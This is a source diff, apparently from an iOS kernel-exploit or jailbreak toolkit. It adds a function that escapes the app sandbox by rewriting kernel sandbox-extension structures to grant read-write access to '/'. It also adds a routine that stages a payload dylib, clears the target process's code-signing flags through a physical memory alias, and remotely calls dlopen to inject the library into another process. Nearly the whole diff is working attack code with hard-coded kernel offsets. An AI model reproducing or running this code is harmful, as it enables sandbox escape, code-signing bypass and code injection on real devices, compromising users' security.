@@ -5,6 +5,8 @@
 #import <arpa/inet.h>
 #import <dlfcn.h>
 #import <errno.h>
+#import <fcntl.h>
+#import <stdio.h>
 #import <mach/arm/thread_status.h>
 #import <mach/mach.h>
 #import <mach/mach_port.h>
@@ -228,6 +230,7 @@ _Static_assert(sizeof(RCDuoSavedStateHead) == 0x10 &&
                "unexpected sparse ARM_SAVED_STATE64 layout");
 
 static _Atomic int gRCDuoHelperExited;
+static BOOL gRCDuoSandboxEscaped = NO;
 static _Atomic int gRCDuoSetcontextProbeStage;
 static ucontext_t gRCDuoSetcontextProbeContext;
 static _Atomic int gRCDuoHelperResult;
@@ -10246,6 +10249,228 @@ static BOOL RCDuoReadTargetMemoryViaAperture(
     return ok && ended;
 }
 
+
+static uint64_t RCDuoSbxCanonical(uint64_t raw) {
+    uint64_t pointer = RCPointerForAccess(raw);
+    if (!RCIsKernelPointer(pointer)) {
+        pointer = RCDecodeSMRPointer(raw);
+    }
+    return pointer;
+}
+
+static BOOL RCDuoSbxReadPointer(uint64_t address, uint64_t *pointerOut,
+                                NSError **error, NSString *label) {
+    uint64_t raw = 0;
+    if (!RCRead64(address, &raw, error, label)) return NO;
+    uint64_t pointer = RCDuoSbxCanonical(raw);
+    if (!RCIsKernelPointer(pointer)) {
+        if (error) *error = RCError(250, [NSString stringWithFormat:
+            @"%@ invalid pointer raw=0x%016llx", label,
+            (unsigned long long)raw]);
+        return NO;
+    }
+    *pointerOut = pointer;
+    return YES;
+}
+
+BOOL krw_duo_escape_sandbox(krw_log_block_t logger, NSError **error) {
+    if (gRCDuoSandboxEscaped) {
+        RCLog(logger, @"RC DUO SBX already_escaped=1");
+        return YES;
+    }
+    if (!krw_duo_remotecall_milestone_is_supported() || !krw_is_ready() ||
+        !gRCDuoWorkerIO || gRCDuoWorkerIO->fd < 0) {
+        if (error) *error = RCError(249,
+            @"sandbox escape requires an attached worker I/O session");
+        return NO;
+    }
+    const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
+    NSError *operationError = nil;
+    BOOL sessionOpen = NO, success = NO;
+    uint64_t selfProc = 0, procRO = 0, ucred = 0, label = 0;
+    uint64_t sandbox = 0, extSet = 0, hdr = 0, prev = 0;
+    uint64_t ext = 0, data = 0, dataLength = 0;
+    gRCProcFindLogger = logger;
+    if (!RCReadSessionBegin(&operationError, @"sbx escape")) goto done;
+    sessionOpen = YES;
+    if (!RCResolveProcByPID(getpid(), krw_info().kernelSlide,
+                            &selfProc, &operationError) ||
+        !RCDuoSbxReadPointer(selfProc + o->proc_ro, &procRO,
+                             &operationError, @"sbx proc_ro") ||
+        !RCDuoSbxReadPointer(procRO + o->proc_ro_ucred, &ucred,
+                             &operationError, @"sbx ucred") ||
+        !RCDuoSbxReadPointer(ucred + 0x78, &label,
+                             &operationError, @"sbx ucred label") ||
+        !RCDuoSbxReadPointer(label + 0x10, &sandbox,
+                             &operationError, @"sbx label sandbox") ||
+        !RCDuoSbxReadPointer(sandbox + 0x10, &extSet,
+                             &operationError, @"sbx ext_set")) {
+        goto done;
+    }
+    RCLog(logger,
+          @"RC DUO SBX chain self=0x%016llx ro=0x%016llx ucred=0x%016llx label=0x%016llx sandbox=0x%016llx ext_set=0x%016llx",
+          (unsigned long long)selfProc, (unsigned long long)procRO,
+          (unsigned long long)ucred, (unsigned long long)label,
+          (unsigned long long)sandbox, (unsigned long long)extSet);
+    /* Option B: move one existing read-class node (bucket 4) into the
+     * read-write class bucket (bucket 0), rewrite its class string in its own
+     * data buffer, and point that extension at "/" with length 1. */
+    if (!RCDuoSbxReadPointer(extSet + 4 * 8, &hdr, &operationError,
+                             @"sbx bucket4 head")) goto done;
+    BOOL found = NO;
+    for (unsigned guard = 0; guard < 64 && RCIsKernelPointer(hdr); ++guard) {
+        uint64_t extRaw = 0, dataRaw = 0;
+        uint64_t candidateExt = 0, candidateData = 0;
+        if (!RCRead64(hdr + 0x08, &extRaw, &operationError,
+                      @"sbx class ext") ||
+            !RCRead64(hdr + 0x00, &dataRaw, &operationError,
+                      @"sbx class next")) {
+            goto done;
+        }
+        candidateExt = RCDuoSbxCanonical(extRaw);
+        if (RCIsKernelPointer(candidateExt)) {
+            uint64_t dataWord = 0, lengthWord = 0;
+            if (RCRead64(candidateExt + 0x40, &dataWord, &operationError,
+                         @"sbx ext data") &&
+                RCRead64(candidateExt + 0x48, &lengthWord, &operationError,
+                         @"sbx ext length")) {
+                candidateData = RCDuoSbxCanonical(dataWord);
+                if (RCIsKernelPointer(candidateData) &&
+                    lengthWord >= 0x41) {
+                    ext = candidateExt;
+                    data = candidateData;
+                    dataLength = lengthWord;
+                    found = YES;
+                    break;
+                }
+            }
+        }
+        prev = hdr;
+        hdr = RCDuoSbxCanonical(dataRaw);
+    }
+    if (!found) {
+        operationError = RCError(251,
+            @"sandbox escape found no suitable read-class extension");
+        goto done;
+    }
+    uint64_t classPtr = data + 0x20;
+    if ((classPtr & 7) != 0) {
+        operationError = RCError(251,
+            @"sandbox escape class buffer was not qword aligned");
+        goto done;
+    }
+    (void)dataLength;
+    RCLog(logger,
+          @"RC DUO SBX chosen hdr=0x%016llx ext=0x%016llx data=0x%016llx len=0x%llx class=0x%016llx",
+          (unsigned long long)hdr, (unsigned long long)ext,
+          (unsigned long long)data, (unsigned long long)dataLength,
+          (unsigned long long)classPtr);
+    const char *rwClass = "com.apple.app-sandbox.read-write";
+    uint8_t classBytes[32] = {0};
+    memcpy(classBytes, rwClass, strlen(rwClass));
+    for (unsigned q = 0; q < 4; ++q) {
+        uint64_t word = 0;
+        memcpy(&word, classBytes + q * 8, 8);
+        if (!RCWrite64(classPtr + q * 8, word, &operationError,
+                       @"sbx class string")) goto done;
+    }
+    uint64_t classTail = 0;
+    if (!RCRead64(classPtr + 32, &classTail, &operationError,
+                  @"sbx class tail read") ||
+        !RCWrite64(classPtr + 32, classTail & ~UINT64_C(0xff),
+                   &operationError, @"sbx class tail write")) goto done;
+    for (unsigned q = 0; q < 4; ++q) {
+        uint64_t want = 0, got = 0;
+        memcpy(&want, classBytes + q * 8, 8);
+        if (!RCRead64(classPtr + q * 8, &got, &operationError,
+                      @"sbx class verify") || got != want) {
+            operationError = RCError(252,
+                @"sandbox escape class string did not verify");
+            goto done;
+        }
+    }
+    uint64_t oldClassPtr = 0;
+    if (!RCRead64(hdr + 0x10, &oldClassPtr, &operationError,
+                  @"sbx old class ptr") ||
+        !RCIsKernelPointer(RCDuoSbxCanonical(oldClassPtr))) {
+        operationError = RCError(252,
+            @"sandbox escape old class pointer was invalid");
+        goto done;
+    }
+    if (!RCWrite64(hdr + 0x10, classPtr, &operationError,
+                   @"sbx hdr class ptr")) goto done;
+    uint64_t classPtrReadback = 0;
+    if (!RCRead64(hdr + 0x10, &classPtrReadback, &operationError,
+                  @"sbx hdr class ptr verify") ||
+        classPtrReadback != classPtr) {
+        (void)RCWrite64(hdr + 0x10, oldClassPtr, NULL,
+                        @"sbx hdr class rollback");
+        operationError = RCError(252,
+            @"sandbox escape hdr class pointer did not verify");
+        goto done;
+    }
+    uint64_t next = 0, newHead = 0;
+    if (!RCDuoSbxReadPointer(hdr, &next, &operationError,
+                             @"sbx hdr next") ||
+        !RCDuoSbxReadPointer(extSet, &newHead, &operationError,
+                             @"sbx bucket0 head") ||
+        !RCWrite64(prev ? prev : (extSet + 4 * 8), next,
+                   &operationError, @"sbx unlink node") ||
+        !RCWrite64(hdr, newHead, &operationError,
+                   @"sbx node next") ||
+        !RCWrite64(extSet, hdr, &operationError,
+                   @"sbx insert node")) {
+        goto done;
+    }
+    if (!RCWrite64(data, UINT64_C(0x2f), &operationError,
+                   @"sbx ext path") ||
+        !RCWrite64(ext + 0x48, UINT64_C(1), &operationError,
+                   @"sbx ext path length")) {
+        goto done;
+    }
+    NSError *endError = nil;
+    if (!RCReadSessionEnd(&endError, @"sbx escape")) {
+        sessionOpen = NO;
+        operationError = endError;
+        goto done;
+    }
+    sessionOpen = NO;
+    errno = 0;
+    int probeFD = open("/var/mobile/.rooootwashere",
+                       O_WRONLY | O_CREAT | O_TRUNC, 0644);
+    int probeErrno = errno;
+    RCLog(logger,
+          @"RC DUO SBX probe_open path=/var/mobile/.rooootwashere fd=%d errno=%d",
+          probeFD, probeErrno);
+    if (probeFD < 0) {
+        operationError = RCError(253, [NSString stringWithFormat:
+            @"sandbox escape verification failed errno=%d", probeErrno]);
+        goto done;
+    }
+    close(probeFD);
+    unlink("/var/mobile/.rooootwashere");
+    gRCDuoSandboxEscaped = YES;
+    RCLog(logger, @"RC DUO SBX PASS escaped=1");
+    success = YES;
+done:
+    if (sessionOpen) {
+        NSError *endError = nil;
+        if (!RCReadSessionEnd(&endError, @"sbx escape cleanup") &&
+            !operationError) {
+            operationError = endError;
+        }
+    }
+    if (!success) {
+        if (!operationError) {
+            operationError = RCError(254, @"sandbox escape failed");
+        }
+        RCLog(logger, @"RC DUO SBX FAIL error=%@",
+              operationError.localizedDescription ?: @"unknown");
+    }
+    if (error) *error = success ? nil : operationError;
+    return success;
+}
+
 static BOOL RCDuoInjectDylibBody(
     RCDuoPACSigner *signer, uint64_t targetThread,
     uint64_t targetOriginalOptions, mach_port_t exceptionPort,
@@ -10852,6 +11077,275 @@ cleanup:
         RCLog(logger, @"RC DUO INJECT FAIL target_pid=%d error=%@",
               targetPID, reportedError.localizedDescription ?: @"unknown");
     }
+    return success;
+}
+
+
+static BOOL RCDuoInjectDylibBodyLocal(
+    RCDuoPACSigner *signer, uint64_t targetThread,
+    uint64_t targetOriginalOptions, mach_port_t exceptionPort,
+    RCDuoExceptionMessage *pending, BOOL *pendingActive,
+    uint64_t targetProc, pid_t targetPID,
+    const uint8_t *payload, size_t payloadSize,
+    krw_log_block_t logger, NSError **error) {
+    const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
+    NSError *operationError = nil, *sessionError = nil;
+    BOOL success = NO, csflagsPatched = NO, readOK = NO, sessionEnded = NO;
+    uint64_t ro = 0, rawRo = 0, originalQword = 0, readbackQword = 0;
+    uint64_t csflagsPA = 0, csflagsAlias = 0;
+    uint32_t originalFlags = 0, patchedFlags = 0;
+    uint64_t setjmpFn = 0, mallocFn = 0, getenvFn = 0, strlenFn = 0;
+    uint64_t dlopenFn = 0, dlerrorFn = 0;
+    uint64_t scratch = 0, pathBuffer = 0, envPtr = 0, callResult = 0;
+    uint64_t handle = 0, envLength = 0, envLength2 = 0;
+    char envBuf[320] = {0};
+    char pathBuf[512] = {0};
+    uint8_t table[0x20];
+    memset(table, 0, sizeof(table));
+
+    if (!RCDuoResolveRemoteSymbol("malloc", &mallocFn, &operationError) ||
+        !RCDuoResolveRemoteSymbol("getenv", &getenvFn, &operationError) ||
+        !RCDuoResolveRemoteSymbol("strlen", &strlenFn, &operationError) ||
+        !RCDuoResolveRemoteSymbol("dlopen", &dlopenFn, &operationError) ||
+        !RCDuoResolveRemoteSymbol("dlerror", &dlerrorFn, &operationError)) {
+        goto cleanup;
+    }
+    if (!RCDuoResolveRemoteSymbol("setjmp", &setjmpFn, NULL)) {
+        if (!RCDuoResolveRemoteSymbol("_setjmp", &setjmpFn,
+                                      &operationError)) goto cleanup;
+    }
+    memcpy(table + 0x10, "TMPDIR", 7);
+    if (!RCDuoCallRemote(signer, targetThread, targetOriginalOptions,
+            exceptionPort, pending, pendingActive, mallocFn,
+            0x400, 0, 0, 0, &scratch, logger, &operationError,
+            @"local-malloc-scratch")) goto cleanup;
+    scratch &= kDuoUserVAMask;
+    if (!scratch) {
+        operationError = RCError(260,
+            @"target malloc returned null for local staging scratch");
+        goto cleanup;
+    }
+    if (!RCDuoRemoteSpill(signer, targetThread, targetOriginalOptions,
+            exceptionPort, pending, pendingActive, scratch, table,
+            sizeof(table), setjmpFn, logger, &operationError)) goto cleanup;
+    if (!RCDuoCallRemote(signer, targetThread, targetOriginalOptions,
+            exceptionPort, pending, pendingActive, getenvFn,
+            scratch + 0x10, 0, 0, 0, &envPtr, logger, &operationError,
+            @"local-getenv-tmpdir")) goto cleanup;
+    envPtr &= kDuoUserVAMask;
+    if (!envPtr) {
+        operationError = RCError(261,
+            @"target getenv(TMPDIR) returned null");
+        goto cleanup;
+    }
+    if (!RCDuoCallRemote(signer, targetThread, targetOriginalOptions,
+            exceptionPort, pending, pendingActive, strlenFn,
+            envPtr, 0, 0, 0, &envLength, logger, &operationError,
+            @"local-strlen-tmpdir")) goto cleanup;
+    if (envLength < 2 || envLength >= sizeof(envBuf) - 32) {
+        operationError = RCError(262, [NSString stringWithFormat:
+            @"target TMPDIR length was invalid: %llu",
+            (unsigned long long)envLength]);
+        goto cleanup;
+    }
+    memset(envBuf, 0, sizeof(envBuf));
+    if (!RCDuoReadTargetMemoryViaAperture(targetProc, envPtr, envBuf,
+            (size_t)envLength + 1, logger, &operationError)) goto cleanup;
+    envBuf[sizeof(envBuf) - 1] = '\0';
+    envLength2 = strlen(envBuf);
+    if (envLength2 < 2 || envLength2 != envLength) {
+        operationError = RCError(263, [NSString stringWithFormat:
+            @"target TMPDIR read mismatch len=%zu expected=%llu value=%s",
+            envLength2, (unsigned long long)envLength, envBuf]);
+        goto cleanup;
+    }
+    snprintf(pathBuf, sizeof(pathBuf), "%s%s%s", envBuf,
+             envBuf[envLength2 - 1] == '/' ? "" : "/",
+             "mirsa_live_edit.dylib");
+    RCLog(logger,
+          @"RC DUO INJECT local_stage path=%s target_pid=%d bytes=%zu tmpdir=%@",
+          pathBuf, targetPID, payloadSize,
+          [NSString stringWithUTF8String:envBuf] ?: @"<non-utf8>");
+    errno = 0;
+    int stageFD = open(pathBuf, O_WRONLY | O_CREAT | O_TRUNC, 0644);
+    int stageErrno = errno;
+    if (stageFD < 0) {
+        operationError = RCError(264, [NSString stringWithFormat:
+            @"local sandbox-escaped open failed path=%s fd=%d errno=%d",
+            pathBuf, stageFD, stageErrno]);
+        goto cleanup;
+    }
+    size_t staged = 0;
+    while (staged < payloadSize) {
+        ssize_t wrote = write(stageFD, payload + staged,
+                              payloadSize - staged);
+        if (wrote > 0) {
+            staged += (size_t)wrote;
+            continue;
+        }
+        if (wrote < 0 && errno == EINTR) continue;
+        break;
+    }
+    int stageWriteErrno = errno;
+    close(stageFD);
+    if (staged != payloadSize) {
+        operationError = RCError(264, [NSString stringWithFormat:
+            @"local payload write failed staged=%zu bytes=%zu errno=%d",
+            staged, payloadSize, stageWriteErrno]);
+        goto cleanup;
+    }
+    RCLog(logger,
+          @"RC DUO INJECT local_stage_done path=%s bytes=%zu",
+          pathBuf, staged);
+
+    if (!RCDuoCallRemote(signer, targetThread, targetOriginalOptions,
+            exceptionPort, pending, pendingActive, mallocFn,
+            0x400, 0, 0, 0, &pathBuffer, logger, &operationError,
+            @"local-malloc-path")) goto cleanup;
+    pathBuffer &= kDuoUserVAMask;
+    if (!pathBuffer) {
+        operationError = RCError(265,
+            @"target malloc returned null for local dylib path");
+        goto cleanup;
+    }
+    if (!RCDuoRemoteSpill(signer, targetThread, targetOriginalOptions,
+            exceptionPort, pending, pendingActive, pathBuffer,
+            (const uint8_t *)(uintptr_t)pathBuf, strlen(pathBuf) + 1,
+            setjmpFn, logger, &operationError)) goto cleanup;
+
+    if (!RCReadSessionBegin(&operationError,
+                            @"local csflags read")) goto cleanup;
+    readOK = RCRead64(targetProc + o->proc_ro, &rawRo,
+                      &operationError, @"local proc_ro");
+    if (readOK) {
+        ro = RCPointerForAccess(rawRo);
+        if (!RCIsKernelPointer(ro)) {
+            readOK = NO;
+            operationError = RCError(266,
+                @"target proc_ro pointer was invalid");
+        }
+    }
+    if (readOK) {
+        readOK = RCRead64(ro + 0x20, &originalQword,
+                          &operationError, @"local csflags qword");
+    }
+    if (readOK) {
+        uint64_t kernelPmap = UINT64_C(0xfffffff00b33cb90) +
+            krw_info().kernelSlide;
+        readOK = RCDuoWalkPmapVA(kernelPmap, ro + 0x20,
+                                 &csflagsPA, &csflagsAlias,
+                                 logger, &operationError);
+        if (readOK) {
+            uint64_t aliasQword = 0;
+            readOK = RCRead64(csflagsAlias, &aliasQword, &operationError,
+                              @"local csflags alias read") &&
+                aliasQword == originalQword;
+            if (!readOK && !operationError) {
+                operationError = RCError(266,
+                    @"proc_ro physical alias did not match expected value");
+            }
+        }
+    }
+    sessionEnded = RCReadSessionEnd(&sessionError,
+                                    @"local csflags read");
+    if (!sessionEnded && !operationError) operationError = sessionError;
+    if (!readOK || !sessionEnded) {
+        if (!operationError) operationError = RCError(266,
+            @"target proc_ro/csflags read failed");
+        goto cleanup;
+    }
+    originalFlags = (uint32_t)(originalQword >> 32);
+    patchedFlags = originalFlags & ~(UINT32_C(0x2000) | UINT32_C(0x10));
+    RCLog(logger,
+          @"RC DUO INJECT csflags target_pid=%d proc=0x%016llx ro=0x%016llx before=0x%08x after=0x%08x clear_mask=0x00002010",
+          targetPID, targetProc, ro, originalFlags, patchedFlags);
+    if (patchedFlags != originalFlags) {
+        uint64_t patchedQword = (originalQword & UINT64_C(0xffffffff)) |
+            ((uint64_t)patchedFlags << 32);
+        if (!RCWrite64(csflagsAlias, patchedQword, &operationError,
+                       @"local csflags clear") ||
+            !RCQuiesceTransport(180000, logger, &operationError,
+                                @"local-csflags-clear")) {
+            goto cleanup;
+        }
+        csflagsPatched = YES;
+        if (!RCReadSessionBegin(&operationError,
+                                @"local csflags verify")) goto cleanup;
+        readOK = RCRead64(ro + 0x20, &readbackQword,
+                          &operationError, @"local csflags verify");
+        sessionError = nil;
+        sessionEnded = RCReadSessionEnd(&sessionError,
+                                        @"local csflags verify");
+        if (!sessionEnded && !operationError) operationError = sessionError;
+        if (!readOK || !sessionEnded || readbackQword != patchedQword) {
+            if (!operationError) operationError = RCError(267,
+                @"target csflags patch did not verify");
+            goto cleanup;
+        }
+        RCLog(logger,
+              @"RC DUO INJECT csflags_verified address=0x%016llx value=0x%016llx",
+              ro + 0x20, readbackQword);
+    }
+    if (!RCDuoCallRemote(signer, targetThread, targetOriginalOptions,
+            exceptionPort, pending, pendingActive, dlopenFn,
+            pathBuffer, 2, 0, 0, &handle, logger, &operationError,
+            @"local-dlopen")) goto cleanup;
+    uint64_t canonicalHandle = handle & kDuoUserVAMask;
+    if (!handle || !canonicalHandle) {
+        uint64_t errorString = 0, errorLength = 0;
+        if (RCDuoCallRemote(signer, targetThread, targetOriginalOptions,
+                exceptionPort, pending, pendingActive, dlerrorFn,
+                0, 0, 0, 0, &errorString, logger, NULL,
+                @"local-dlerror") &&
+            (errorString &= kDuoUserVAMask) &&
+            RCDuoCallRemote(signer, targetThread, targetOriginalOptions,
+                exceptionPort, pending, pendingActive, strlenFn,
+                errorString, 0, 0, 0, &errorLength, logger, NULL,
+                @"local-dlerror-len") &&
+            errorLength > 0 && errorLength < 300 &&
+            RCDuoReadTargetMemoryViaAperture(targetProc, errorString,
+                pathBuf, (size_t)errorLength + 1, logger, NULL)) {
+            pathBuf[sizeof(pathBuf) - 1] = '\0';
+            RCLog(logger, @"RC DUO INJECT dlerror=%s", pathBuf);
+        }
+        operationError = RCError(268, [NSString stringWithFormat:
+            @"target dlopen returned null handle=0x%016llx", handle]);
+        goto cleanup;
+    }
+    RCLog(logger,
+          @"RC DUO INJECT dlopen=PASS handle=0x%016llx target_pid=%d path=%s",
+          handle, targetPID, pathBuf);
+    success = YES;
+cleanup:
+    if (csflagsPatched) {
+        NSError *restoreError = nil;
+        BOOL restored = csflagsAlias &&
+            RCWrite64(csflagsAlias, originalQword, &restoreError,
+                      @"local csflags restore");
+        if (restored &&
+            RCQuiesceTransport(180000, logger, &restoreError,
+                               @"local-csflags-restore")) {
+            csflagsPatched = NO;
+            RCLog(logger,
+                  @"RC DUO INJECT csflags_restored address=0x%016llx value=0x%016llx target_pid=%d",
+                  ro + 0x20, originalQword, targetPID);
+        } else {
+            RCLog(logger,
+                  @"RC DUO INJECT csflags_restore_failed=1 address=0x%016llx original=0x%016llx target_pid=%d reboot_required=1",
+                  ro + 0x20, originalQword, targetPID);
+            if (!operationError) operationError = restoreError ?:
+                RCError(269, @"target csflags restore failed");
+            success = NO;
+        }
+    }
+    if (!success) {
+        NSError *reportedError = operationError ?:
+            RCError(270, @"local dylib injection failed");
+        if (error) *error = reportedError;
+        RCLog(logger, @"RC DUO INJECT FAIL target_pid=%d error=%@",
+              targetPID, reportedError.localizedDescription ?: @"unknown");
+    }
+    (void)callResult;
     return success;
 }
 
@@ -12679,6 +13173,12 @@ BOOL krw_duo_inject_dylib(const char *targetName, NSData *payload,
         RCDuoExceptionMessage *pending, BOOL *pendingActive,
         uint64_t targetProc, pid_t targetPID, krw_log_block_t bodyLogger,
         NSError **bodyError) {
+        if (gRCDuoSandboxEscaped) {
+            return RCDuoInjectDylibBodyLocal(
+                signer, targetThread, targetOriginalOptions, exceptionPort,
+                pending, pendingActive, targetProc, targetPID,
+                heldPayload.bytes, heldPayload.length, bodyLogger, bodyError);
+        }
         return RCDuoInjectDylibBody(
             signer, targetThread, targetOriginalOptions, exceptionPort,
             pending, pendingActive, targetProc, targetPID,
